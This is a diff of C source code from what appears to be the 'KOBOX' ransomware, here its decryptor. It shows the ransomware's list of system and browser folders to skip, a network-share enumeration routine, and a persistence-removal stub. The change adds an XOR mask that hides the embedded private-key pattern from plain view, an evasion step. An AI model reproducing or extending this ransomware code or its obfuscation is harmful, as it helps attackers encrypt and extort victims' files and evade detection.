@@ -43,7 +43,10 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
 
 static const WCHAR* black[] = { L"Windows", L"Windows.old", L"Tor Browser", L"Internet Explorer", L"Google", L"Opera", L"Opera Software", L"Mozilla", L"Mozilla Firefox", L"$Recycle.Bin", L"ProgramData", L"All Users", L"autorun.inf", L"boot.ini", L"bootfont.bin", L"bootsect.bak", L"bootmgr", L"bootmgr.efi", L"bootmgfw.efi", L"BOOTNXT", L"bootsect.bak", L"desktop.ini", L"iconcache.db", L"ntldr", L"ntuser.dat", L"ntuser.dat.log", L"ntuser.ini", L"thumbs.db", L"ecdh_pub_k.bin", L"Program Files", L"Program Files (x86)", L"..", L"." };
 
-static BYTE m_priv[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
+static BYTE m_priv_x[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
+static BYTE m_mask[32] = "kobxmaskxxxxxxxxxxxxxxxxxxxxxxx";
+static BYTE m_priv[32];
+static void _mpriv_init(void) { for (int i = 0; i < 32; i++) m_priv[i] = (BYTE)(m_priv_x[i] ^ m_mask[i]); }
 
 #define VERSION_MUTEX ID_MUTEX
 
@@ -302,6 +305,7 @@ void enum_shares(LPCWSTR addr) {
 static void _unpersist();
 
 void entry() {
+    _mpriv_init();
     MessageBoxA(0, "KOBOX decryption\r\n\r\nClose every application that uses the affected files,\r\nthen press OK to begin.", "KOBOX", MB_ICONINFORMATION | MB_TOPMOST);
     int argc = 0;
     LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
